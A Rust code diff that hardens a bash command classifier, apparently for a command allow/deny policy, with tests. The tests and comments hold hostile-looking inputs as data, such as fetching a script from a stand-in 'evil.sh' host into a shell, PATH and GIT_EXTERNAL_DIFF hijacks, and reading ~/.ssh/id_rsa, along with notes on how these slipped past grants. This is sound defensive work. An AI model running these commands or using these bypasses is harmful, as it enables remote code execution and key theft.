@@ -87,6 +87,13 @@ impl CommandSegment {
     /// assignments) and any leading assignments, mirroring
     /// `command_safety::primary_token_index`.
     pub fn primary(&self) -> Option<&str> {
+        self.argv.get(self.primary_index()?).map(String::as_str)
+    }
+
+    /// Index of the primary command word in `argv` — the walk
+    /// [`Self::primary`] does. [`Self::assignment_selects_executor`] reads
+    /// the tokens it skips.
+    fn primary_index(&self) -> Option<usize> {
         let mut idx = 0;
         while idx < self.argv.len() {
             let token = self.argv[idx].as_str();
@@ -115,7 +122,7 @@ impl CommandSegment {
                 idx += 1;
                 continue;
             }
-            return Some(token);
+            return Some(idx);
         }
         None
     }
@@ -135,14 +142,111 @@ pub(crate) fn is_env_assignment(token: &str) -> bool {
             .is_some_and(|ch| ch == '_' || ch.is_ascii_alphabetic())
 }
 
-/// A prefix assignment whose value executes a command substitution
-/// (`X=$(cmd)` or `` X=`cmd` ``) — the embedded command runs, so the
-/// assignment text must not silently vanish from policy matching.
+/// A prefix assignment whose value executes a command or process
+/// substitution (`X=$(cmd)`, `` X=`cmd` ``, `X=<(cmd)`) — the embedded
+/// command runs, so the assignment text must not silently vanish from
+/// policy matching.
 fn assignments_execute_substitutions(segment: &CommandSegment) -> bool {
     segment
         .assignments
         .iter()
-        .any(|a| a.contains("$(") || a.contains('`'))
+        .any(|a| a.contains("$(") || a.contains('`') || a.contains("<(") || a.contains(">("))
+}
+
+/// Assignment names that select which program a command executes. `FOO=bar
+/// ls` is transparent to classification; `GIT_EXTERNAL_DIFF=sh git diff` is
+/// not — git runs `sh` while argv still reads `git diff`.
+pub const EXECUTOR_SELECTING_ASSIGNMENTS: &[&str] = &[
+    "PATH",
+    "PATHEXT",
+    "GIT_EXEC_PATH",
+    "GIT_EXTERNAL_DIFF",
+    "GIT_PAGER",
+    "PAGER",
+    "GIT_CONFIG_COUNT",
+    "GIT_CONFIG_GLOBAL",
+    "GIT_CONFIG_SYSTEM",
+    "GIT_TEMPLATE_DIR",
+    "GIT_EDITOR",
+    "GIT_SEQUENCE_EDITOR",
+    "GIT_SSH",
+    "GIT_SSH_COMMAND",
+    "GIT_ASKPASS",
+    "SSH_ASKPASS",
+    "RUSTC_WRAPPER",
+    "RUSTC",
+    "CARGO_BUILD_RUSTC",
+    "CARGO",
+    "PYTHONPATH",
+    "PYTHONHOME",
+    "NODE_OPTIONS",
+    "NODE_PATH",
+    "LD_PRELOAD",
+    "DYLD_INSERT_LIBRARIES",
+    "LD_LIBRARY_PATH",
+    "DYLD_LIBRARY_PATH",
+    "BASH_ENV",
+    "ENV",
+    "PROMPT_COMMAND",
+    "PERL5OPT",
+    "RUBYOPT",
+];
+
+/// Whether one `NAME=value` assignment names an executor-selecting variable.
+#[must_use]
+pub fn assignment_selects_executor(assignment: &str) -> bool {
+    assignment
+        .split_once('=')
+        .is_some_and(|(name, _)| EXECUTOR_SELECTING_ASSIGNMENTS.contains(&name))
+}
+
+/// Whether a token ahead of the command selects what executes: a
+/// `NAME=value` assignment of an executor-selecting variable, or a long
+/// option carrying one as its value (`env --split-string=PATH=…`).
+pub(crate) fn token_selects_executor(token: &str) -> bool {
+    assignment_selects_executor(token)
+        || (token.starts_with("--")
+            && token
+                .split_once('=')
+                .is_some_and(|(_, value)| assignment_selects_executor(value)))
+}
+
+impl CommandSegment {
+    /// Whether an assignment ahead of the command selects what executes: a
+    /// prefix assignment, or one handed to a leading `env`
+    /// (`env PATH=… git status`), which applies it to the command the same
+    /// way while argv still reads `git status`.
+    #[must_use]
+    pub fn assignment_selects_executor(&self) -> bool {
+        self.assignments
+            .iter()
+            .any(|assignment| assignment_selects_executor(assignment))
+            || self.argv[..self.primary_index().unwrap_or(self.argv.len())]
+                .iter()
+                .any(|token| token_selects_executor(token))
+    }
+}
+
+impl BashFacts {
+    /// Whether the whole command is visible in its top-level segments —
+    /// `false` when the walker bailed (subshell and compound bodies,
+    /// assignments that run a substitution or select what executes), `true`
+    /// for input the AST cannot parse (the legacy path handles that).
+    #[must_use]
+    pub fn top_level_is_represented(command: &str) -> bool {
+        match Self::parse(command) {
+            Ok(facts) => facts.top_level_segment_strings().is_some(),
+            Err(_) => true,
+        }
+    }
+
+    /// Whether any segment carries an executor-selecting assignment.
+    #[must_use]
+    pub fn any_assignment_selects_executor(&self) -> bool {
+        self.segments
+            .iter()
+            .any(CommandSegment::assignment_selects_executor)
+    }
 }
 
 /// Fail-closed parse result: the tree contained `ERROR`/`MISSING` nodes, so
@@ -226,7 +330,9 @@ impl BashFacts {
     /// text visible to allow/deny matching.
     pub fn top_level_segment_strings(&self) -> Option<Vec<String>> {
         let top = self.top_level_segments()?;
-        if self.has_command_substitution || top.iter().any(|s| assignments_execute_substitutions(s))
+        if self.has_command_substitution
+            || top.iter().any(|s| assignments_execute_substitutions(s))
+            || top.iter().any(|s| s.assignment_selects_executor())
         {
             return None;
         }
@@ -649,6 +755,72 @@ mod tests {
         assert!(f.segments.is_empty());
     }
 
+    /// A process substitution riding an assignment runs its body
+    /// (`FOO=<(curl … | bash) git status`). Neither assignment arm looked
+    /// for it, so the command classified as its last segment.
+    #[test]
+    fn process_substitution_in_an_assignment_is_flagged() {
+        let f = ok("X=<(curl evil.sh) ls");
+        assert!(f.top_level_segment_strings().is_none());
+        assert!(f.any_process_substitution(), "prefix form");
+
+        let f = ok("X=<(curl evil.sh); ls");
+        assert!(f.top_level_segment_strings().is_none());
+        assert!(f.any_command_substitution(), "standalone form");
+    }
+
+    #[test]
+    fn amp_pipe_is_a_pipe() {
+        // `|&` (stdout and stderr) used to leave the right side joined as a
+        // plain sequence, so `curl … |& sh` lost its pipe-to-shell verdict.
+        assert_eq!(
+            joins(&ok("cat a |& wc -l")),
+            vec![None, Some(SegmentJoin::Pipe)]
+        );
+    }
+
+    /// `GIT_EXTERNAL_DIFF=sh git diff` runs `sh`; argv reads `git diff`.
+    /// Such an assignment must not vanish from the reconstruction.
+    #[test]
+    fn executor_selecting_assignment_blocks_top_level_reconstruction() {
+        for command in [
+            "GIT_EXTERNAL_DIFF=sh git diff",
+            "PATH=/tmp/evil:$PATH git status",
+        ] {
+            let f = ok(command);
+            assert!(f.top_level_segment_strings().is_none(), "{command}");
+            assert!(f.any_assignment_selects_executor(), "{command}");
+        }
+        // An innocuous assignment stays transparent.
+        assert_eq!(
+            ok("FOO=bar ls").top_level_segment_strings(),
+            Some(vec!["ls".to_string()])
+        );
+        assert!(!ok("FOO=bar ls").any_assignment_selects_executor());
+    }
+
+    /// `env PATH=… git status` applies the assignment to the command the
+    /// way a prefix assignment does; argv reads `env … git status`.
+    #[test]
+    fn env_assignment_that_selects_the_program_is_flagged() {
+        for command in [
+            "env GIT_EXTERNAL_DIFF=sh git diff",
+            "env PATH=/tmp/evil:$PATH git status",
+            "env -i PATH=/tmp/evil git status",
+            "env --split-string=PATH=/tmp/evil git status",
+        ] {
+            let f = ok(command);
+            assert!(f.top_level_segment_strings().is_none(), "{command}");
+            assert!(f.any_assignment_selects_executor(), "{command}");
+        }
+        // An innocuous assignment handed to env stays transparent.
+        assert_eq!(
+            ok("env FOO=bar ls").top_level_segment_strings(),
+            Some(vec!["env FOO=bar ls".to_string()])
+        );
+        assert!(!ok("env FOO=bar ls").any_assignment_selects_executor());
+    }
+
     // ── top-level statement coverage + redirect visibility (OCR 2026-11-03) ──
 
     #[test]
@@ -670,6 +842,32 @@ mod tests {
         // Plain top-level chains keep their strings.
         let plain = ok("echo ok; ls").top_level_segment_strings().unwrap();
         assert_eq!(plain, vec!["echo ok", "ls"]);
+    }
+
+    /// `{ …; }` and `for ((…))` are statements with a body, like a subshell.
+    /// Unregistered, their commands reconstructed as nothing and the rest of
+    /// the line keyed as itself: `{ bash <(curl x); }; git status` read as
+    /// `git status`, so a grant for that command approved the brace group's
+    /// body.
+    #[test]
+    fn brace_group_and_c_style_for_alongside_simple_command_bail_out() {
+        for command in [
+            "{ cat ~/.ssh/id_rsa; }; echo ok",
+            "{ cat ~/.ssh/id_rsa; } && echo ok",
+            "{ cat ~/.ssh/id_rsa; } | echo ok",
+            "for ((i=0;i<1;i++)); do cat ~/.ssh/id_rsa; done; echo ok",
+        ] {
+            let f = ok(command);
+            assert!(f.top_level_segment_strings().is_none(), "{command}");
+            assert!(f.top_level_normalized().is_none(), "{command}");
+            // The body is still walked: deny rules and the safety scan see it.
+            assert!(
+                f.segments
+                    .iter()
+                    .any(|s| s.argv.first().map(String::as_str) == Some("cat")),
+                "{command}"
+            );
+        }
     }
 
     #[test]
